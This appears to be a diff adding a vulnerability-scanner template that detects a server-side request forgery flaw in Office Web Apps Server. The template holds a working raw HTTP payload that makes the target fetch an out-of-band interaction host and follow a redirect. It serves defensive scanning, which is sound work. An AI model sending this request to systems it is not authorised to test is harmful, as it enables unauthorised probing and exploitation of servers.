@@ -1,0 +1,25 @@
+id: office-webapps-ssrf
+info:
+  name: Office Web Apps Server Full Read - Server Side Request Forgery
+  severity: high
+  tags:
+  - microsoft
+  - office-webapps
+  - redirect
+  - vuln
+requests:
+- raw:
+  - 'GET /oh/wopi/files/@/wFileId/contents?wFileId=http://{{oast}}/{{string}}.xlsx%3fbody={{string}}%26header=Location:http://oast.pro%26status=302&access_token_ttl=0
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(interactsh_protocol, 'http') || contains(interactsh_protocol, 'dns')
+    - contains(body,'<h1> Interactsh Server </h1>')
+    - status_code == 200
+    condition: and
